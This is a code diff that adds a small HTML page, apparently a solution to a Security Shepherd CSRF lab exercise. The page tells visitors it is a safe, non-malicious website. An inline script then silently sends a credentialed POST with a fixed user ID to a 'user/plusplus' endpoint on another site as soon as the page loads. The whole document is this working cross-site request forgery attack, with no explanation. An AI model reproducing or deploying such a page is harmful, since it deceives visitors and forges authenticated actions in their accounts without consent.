@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Csrf gitlab pages</title>
+</head>
+<body>
+  <h1>Very safe website !</h1>
+  <p>Hello, this is  my new website, and it absolutely not malicious.</p>
+    <script>
+        const params = new URLSearchParams({
+            userId: 'fe009e27fa7c0c046abf0c36b89052826c42ca2b'
+        });
+        fetch(`https://secshep.isc.heia-fr.ch/user/plusplus?${params.toString()}`, {
+            method: 'POST',
+            credentials: 'include'
+        });
+  </script>
+</body>
+</html>
